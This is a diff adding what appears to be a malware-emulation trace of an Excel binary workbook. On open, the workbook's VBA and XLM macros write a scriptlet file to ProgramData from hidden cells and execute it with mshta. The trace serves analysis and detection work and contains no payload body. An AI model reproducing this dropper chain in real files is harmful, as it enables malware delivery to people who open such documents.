@@ -1,0 +1,11 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoint: Workbook_Open
+VBA:ThisWorkbook.cls:10::Workbook_Open           , EnvEmulation      , Environ("allusersprofile") -> "C:\\ProgramData"
+VBA:ThisWorkbook.cls:10::Workbook_Open           , DocumentData      , Sheets("Macro1").Range("A1") -> "C:\\ProgramData\\NKtieMEFYtpS.sct"
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Macro1!A12
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!A12
+XLM:A15                                          , HostAction        , FOPEN("C:\ProgramData\NKtieMEFYtpS.sct",3)
+XLM:A19                                          , FullEvaluation    , FOR.CELL("CurrentCell",BTRR167:BTRR11914,TRUE)
+XLM:A46                                          , HostAction        , FCLOSE("C:\ProgramData\NKtieMEFYtpS.sct")
+XLM:A48                                          , HostAction        , EXEC("mshta ""C:\ProgramData\NKtieMEFYtpS.sct""")
+XLM:A55                                          , End               , HALT()
